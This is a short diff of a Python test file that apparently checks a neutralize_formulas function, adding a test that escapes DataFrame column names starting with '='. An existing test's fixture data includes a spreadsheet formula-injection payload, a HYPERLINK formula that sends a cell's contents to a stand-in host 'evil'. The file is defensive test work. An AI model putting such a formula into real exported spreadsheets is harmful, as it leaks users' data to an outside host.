@@ -21,6 +21,9 @@ from tests.test_assistant_mimic import FakeClient, response, text_block, tool_bl
 
 
 class TestFormulaInjection:
+    def test_column_names_that_start_a_formula_are_neutralized(self):
+        assert list(neutralize_formulas(pd.DataFrame({"=1+1": ["a"], "State": ["GA"]})).columns) == ["'=1+1", "State"]
+
     def test_text_cells_that_start_a_formula_are_neutralized(self):
         frame = pd.DataFrame(
             {"sponsor": ['=HYPERLINK("http://evil/?x="&A2,"click")', "+1", "@SUM(A1)", "Emory"], "n": [1, -2, 3, 4]}
